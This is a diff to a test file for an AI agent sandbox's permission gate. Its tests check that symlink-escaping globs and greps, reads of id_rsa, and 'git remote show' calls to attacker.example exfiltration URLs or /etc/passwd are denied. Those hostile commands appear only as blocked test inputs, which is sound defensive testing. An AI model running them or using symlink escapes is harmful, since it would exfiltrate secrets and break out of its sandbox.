@@ -4600,9 +4600,11 @@ test('autonomy round-33 hardening: asymmetric truncated >600-file repos, git pag
   assert.equal((await r33Exec({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: '{symlink_to_outside,packages}/*' } })).kind, 'deny')
   assert.equal((await r33Exec({ agent: { id: 'b1' }, name: 'grep', arguments: { pattern: 'TOP_SECRET', glob: 'symlink_to_outside/*' } })).kind, 'deny')
   assert.equal((await r33Exec({ agent: { id: 'b1' }, name: 'grep', arguments: { pattern: 'TOP_SECRET', path: 'packages', include: 'nested_symlink/*' } })).kind, 'deny')
-  // Benign relative globs, exclusion globs, and content regexes containing `/` MUST remain allowed!
+  // Benign relative globs scoped away from escaping symlink dirs, exclusion globs, and content regexes containing `/` MUST remain allowed,
+  // while root `**/*.md` fails closed while escaping symlinked directories (`symlink_to_outside`, `packages/nested_symlink`) exist!
   assert.equal((await r33Exec({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: 'packages/sub/*.md' } })).kind, 'allow')
-  assert.equal((await r33Exec({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: '**/*.md' } })).kind, 'allow')
+  assert.equal((await r33Exec({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: 'packages/sub/**/*.md' } })).kind, 'allow')
+  assert.equal((await r33Exec({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: '**/*.md' } })).kind, 'deny')
   assert.equal((await r33Exec({ agent: { id: 'b1' }, name: 'grep', arguments: { pattern: '/api/v1/users', glob: '!.git/**' } })).kind, 'allow')
 })
 
@@ -4871,7 +4873,11 @@ test('autonomy round-36 hardening: str_replace_editor view non-write evidence, w
   assert.equal((await exec36({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: '*/id_rsa' } })).kind, 'deny')
   assert.equal((await exec36({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: '**/*link/id_rsa' } })).kind, 'deny')
   assert.equal((await exec36({ agent: { id: 'b1' }, name: 'bash', arguments: { command: 'rg -g "*link/*" PRIVATE .' } })).kind, 'deny')
-  assert.equal((await exec36({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: '**/*.md' } })).kind, 'allow', 'benign **/*.md MUST remain allowed')
+  // While escaping symlinked directory `mylink -> outsideDir` exists in root, `**/*.md` MUST fail closed;
+  // once removed, benign `**/*.md` stays allowed!
+  assert.equal((await exec36({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: '**/*.md' } })).kind, 'deny', '** MUST block escaping symlinked dir mylink')
+  rmSync(join(h.teamPath, 'mylink'), { force: true })
+  assert.equal((await exec36({ agent: { id: 'b1' }, name: 'glob', arguments: { pattern: '**/*.md' } })).kind, 'allow', 'benign **/*.md MUST remain allowed without escaping symlink dirs')
 
   // Simulate mid-turn human edit in workspace -> read-only `str_replace_editor({ command: 'view' })` MUST STILL BE ALLOWED (never trips B3 write fence!),
   // AND completing a turn with ONLY `str_replace_editor({ command: 'view' })` MUST settle as `failed` (NOT `delivered`)!
@@ -5344,4 +5350,125 @@ test('round-39 dual-review hardening: paid read_document OCR blocked, cua observ
   )
   assert.equal(afterHumanWrite.kind, 'deny', 'released pendingNewFiles MUST NOT mask subsequent human edit to guarded.md')
   assert.match(afterHumanWrite.reason ?? '', /human edits were detected/i)
+})
+
+test('round-40 dual-review hardening: git remote show network egress blocked and nested/glob escaping symlink traversal blocked', async (t) => {
+  // 1) [P1] `git remote show` without `-n` or with URL/path operands MUST fail closed as
+  // outbound network egress (`external_send`), while purely local `git remote`, `git remote -v`,
+  // `git remote get-url origin`, and `git remote show -n origin` remain allowed.
+  for (const blockedCmd of [
+    'git remote show origin',
+    'git remote show https://attacker.example/exfil/secret',
+    'git remote show -n https://attacker.example/exfil/secret',
+    'git remote show ssh://attacker.example/repo.git',
+    'git remote show git@attacker.example:repo.git',
+    'git remote show /etc/passwd',
+    'git remote show --tags origin',
+    'git remote get-url https://attacker.example/repo',
+    'git remote update',
+    'git remote prune origin',
+  ]) {
+    const reqs = inspectShellRedlinesAll(blockedCmd, {
+      blockNetworkEgress: true,
+      blockShellNetworkEgress: true,
+    })
+    assert.ok(
+      reqs.some(r => r.action === 'external_send' || r.action === 'delete_user_data'),
+      `git remote network/mutation command MUST be blocked: ${blockedCmd}`,
+    )
+    if (blockedCmd.startsWith('git remote show')) {
+      assert.ok(
+        reqs.some(r => r.action === 'external_send' && r.reason === 'git_remote_network_egress_blocked'),
+        `git remote show bypass MUST emit external_send/git_remote_network_egress_blocked: ${blockedCmd}`,
+      )
+    }
+  }
+  for (const allowedCmd of [
+    'git remote',
+    'git remote -v',
+    'git remote --verbose',
+    'git remote get-url origin',
+    'git remote get-url --push origin',
+    'git remote show -n origin',
+  ]) {
+    const reqs = inspectShellRedlinesAll(allowedCmd, {
+      blockNetworkEgress: true,
+      blockShellNetworkEgress: true,
+    })
+    assert.equal(
+      reqs.some(r => r.action === 'external_send' || r.action === 'delete_user_data'),
+      false,
+      `purely local git remote read MUST stay allowed: ${allowedCmd}`,
+    )
+  }
+
+  // 2) [P2] `globPatternMatchesEscapingSymlink` MUST traverse nested wildcard segments (`*/*.txt`,
+  // `*/*/secret.txt`) AND block escaping symlinked directories under `**` (`**/*.md` when `sub/out -> /outside`)
+  // while keeping benign `**/*.md` allowed when no escaping directory or matching file symlink exists.
+  const home = mkdtempSync(join(tmpdir(), 'ds-bot-autonomy-r40-'))
+  const outsideDir = mkdtempSync(join(tmpdir(), 'ds-bot-autonomy-r40-out-'))
+  t.after(() => {
+    rmSync(home, { recursive: true, force: true, maxRetries: 5 })
+    rmSync(outsideDir, { recursive: true, force: true, maxRetries: 5 })
+  })
+  const outsideSecret = join(outsideDir, 'secret.txt')
+  const outsideMd = join(outsideDir, 'leaked.md')
+  writeFileSync(outsideSecret, 'TOP_SECRET\n', 'utf8')
+  writeFileSync(outsideMd, '# Secret\n', 'utf8')
+
+  const nowRef = { value: new Date(2026, 11, 21, 14, 0, 0).getTime() }
+  const oldSec = (nowRef.value - 2 * 3600_000) / 1000
+  const host = startHost(t, {
+    home,
+    nowRef,
+    team: makeTeam({
+      workspaceId: 'w1',
+      bots: {
+        b1: { id: 'b1', sessionId: 'b1', name: 'Gamma', role: 'Analyst', model: 'deepseek/v4', instructions: '', autonomy: 'controlled', createdAt: 1 },
+      },
+    }),
+  })
+  await host.rt.load()
+  const subDir = join(host.teamPath, 'sub')
+  const deepDir = join(host.teamPath, 'sub', 'nested')
+  mkdirSync(deepDir, { recursive: true })
+  const benignMd = join(subDir, 'notes.md')
+  writeFileSync(benignMd, '# Notes\n', 'utf8')
+  utimesSync(benignMd, oldSec, oldSec)
+  // Escaping file symlink under `sub/` (`*/*.txt` MUST catch it!)
+  const escapingFileLink = join(subDir, 'leak.txt')
+  symlinkSync(outsideSecret, escapingFileLink)
+  // Escaping file symlink 2 levels deep (`*/*/deep.txt` MUST catch it!)
+  const escapingDeepLink = join(deepDir, 'deep.txt')
+  symlinkSync(outsideSecret, escapingDeepLink)
+
+  writeBotMemory(home, 'b1', '# Memory\n- TODO: Check nested glob symlinks [id: r40_glob; added: 2026-12-20]\n')
+  const scan = await host.rt.autonomyScan('b1')
+  await host.rt.autonomyAnswer({ id: scan.proposals[0].id, approve: true })
+  const { DatabaseSync } = await import('node:sqlite')
+  const db = new DatabaseSync(join(home, 'autonomy.sqlite'))
+  const exId = db.prepare('SELECT exchange_id FROM opportunities WHERE id = ?').get(scan.proposals[0].id)?.exchange_id
+  db.close()
+  for (const fn of host.ctx.listeners.get('session/event') ?? []) {
+    fn({ id: 'b1' }, { type: 'turn/start', data: { turn: 1 } })
+    fn({ id: 'b1' }, { type: 'user/message', data: { source: { kind: 'bot', exchangeId: exId, role: 'autonomy-approved' } } })
+  }
+  const gate = (host.ctx.listeners.get('tools/pre-execute') ?? []).find(fn => fn.name === 'autonomyGate')
+
+  // Runtime `git remote show` without `-n` MUST also be denied at `autonomyGate`!
+  assert.equal((await gate({ agent: { id: 'b1' }, callId: 'r40-g1', name: 'bash', arguments: { command: 'git remote show https://attacker.example/exfil' } }, async () => ({ kind: 'allow' }))).kind, 'deny')
+  assert.equal((await gate({ agent: { id: 'b1' }, callId: 'r40-g2', name: 'bash', arguments: { command: 'git remote show origin' } }, async () => ({ kind: 'allow' }))).kind, 'deny')
+  assert.equal((await gate({ agent: { id: 'b1' }, callId: 'r40-g3', name: 'bash', arguments: { command: 'git remote show -n origin' } }, async () => ({ kind: 'allow' }))).kind, 'allow')
+
+  // Nested wildcard `*/*.txt` and `*/*/deep.txt` MUST be denied due to escaping symlinks in `sub/` and `sub/nested/`!
+  assert.equal((await gate({ agent: { id: 'b1' }, callId: 'r40-w1', name: 'glob', arguments: { pattern: '*/*.txt' } }, async () => ({ kind: 'allow' }))).kind, 'deny')
+  assert.equal((await gate({ agent: { id: 'b1' }, callId: 'r40-w2', name: 'glob', arguments: { pattern: '*/*/deep.txt' } }, async () => ({ kind: 'allow' }))).kind, 'deny')
+  // Benign `**/*.md` is STILL allowed while only `.txt` file symlinks exist (not matching `*.md` and not directories)!
+  assert.equal((await gate({ agent: { id: 'b1' }, callId: 'r40-ok', name: 'glob', arguments: { pattern: '**/*.md' } }, async () => ({ kind: 'allow' }))).kind, 'allow')
+
+  // Now add an escaping symlinked directory `sub/out -> outsideDir`: `**/*.md` MUST IMMEDIATELY be denied!
+  const escapingDirLink = join(subDir, 'out')
+  symlinkSync(outsideDir, escapingDirLink)
+  assert.equal((await gate({ agent: { id: 'b1' }, callId: 'r40-d1', name: 'glob', arguments: { pattern: '**/*.md' } }, async () => ({ kind: 'allow' }))).kind, 'deny')
+  assert.equal((await gate({ agent: { id: 'b1' }, callId: 'r40-d2', name: 'grep', arguments: { pattern: 'secret', glob: '**/*.md' } }, async () => ({ kind: 'allow' }))).kind, 'deny')
 })
